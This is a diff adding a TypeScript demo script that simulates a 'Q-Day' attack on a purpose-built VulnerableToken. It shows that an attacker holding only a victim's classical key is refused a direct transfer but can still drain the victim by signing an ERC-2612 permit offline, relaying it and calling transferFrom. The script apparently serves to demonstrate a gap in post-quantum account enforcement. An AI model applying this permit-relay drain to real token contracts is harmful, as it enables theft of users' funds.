@@ -1,0 +1,42 @@
+/**
+ * Q-Day simulation. Attacker A has V's CLASSICAL key only (not V's ML-DSA-87 key).
+ *  1. A tries to move V's tokens directly as V  -> QoreChain refuses (no PQ window for V).
+ *  2. A signs an ERC-2612 permit as V offline and relays it from A's own account -> V drained.
+ */
+import { type Address } from "viem";
+import { pub, wallet, victim, attacker, tokenAbi, loadDeployments, signPermit, recordTx, fmt, c, step, txLine } from "./lib.ts";
+
+const d = loadDeployments();
+const token = d.contracts.VulnerableToken as Address;
+const V = victim(), A = attacker();
+const bal = () => Promise.all([V, A].map((x) => pub.readContract({ address: token, abi: tokenAbi, functionName: "balanceOf", args: [x.address] })));
+
+let [bv, ba] = await bal();
+console.log(c.bold(`VulnerableToken ${token}`) + `\n  V ${fmt(bv)}   A ${fmt(ba)}`);
+
+step("1. A sends a tx AS V using the stolen classical key (direct transfer)");
+try {
+  const h = await wallet(V).writeContract({ address: token, abi: tokenAbi, functionName: "transfer", args: [A.address, bv], gas: 100_000n });
+  console.log(c.red(`  accepted?! ${h}: V has an open EVM window. Close it for the demo.`));
+} catch (e) {
+  console.log(c.green("  REFUSED by QoreChain: ") + c.dim(((e as Error).message.match(/(pqc[^\n]*|codespace[^\n]*)/i)?.[0] ?? (e as Error).message.split("\n")[0]).slice(0, 160)));
+  console.log("  account-layer PQ enforcement works. V's account is safe... right?");
+}
+
+step("2. A signs a permit as V OFFLINE (classical key only), then relays it from A's own account");
+const deadline = BigInt(Math.floor(Date.now() / 1000) + 3600);
+const p = await signPermit(token, A.address, bv, deadline);
+console.log(c.dim(`  permit(owner=V, spender=A, value=${fmt(bv)}, nonce=${p.nonce}) sig v=${p.v} r=${p.r.slice(0, 12)}…`));
+const wa = wallet(A);
+const h1 = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "permit", args: [p.owner, A.address, bv, deadline, p.v, p.r, p.s] });
+await pub.waitForTransactionReceipt({ hash: h1 });
+txLine("permit       ", h1);
+const h2 = await wa.writeContract({ address: token, abi: tokenAbi, functionName: "transferFrom", args: [V.address, A.address, bv] });
+await pub.waitForTransactionReceipt({ hash: h2 });
+txLine("transferFrom ", h2);
+recordTx("attackVulnerablePermit", h1);
+recordTx("attackVulnerable", h2);
+
+[bv, ba] = await bal();
+console.log(`\n  V ${c.red(fmt(bv))}   A ${c.red(fmt(ba))}`);
+console.log(c.red("  DRAINED. V never sent a transaction, so no ML-DSA check ever ran."));
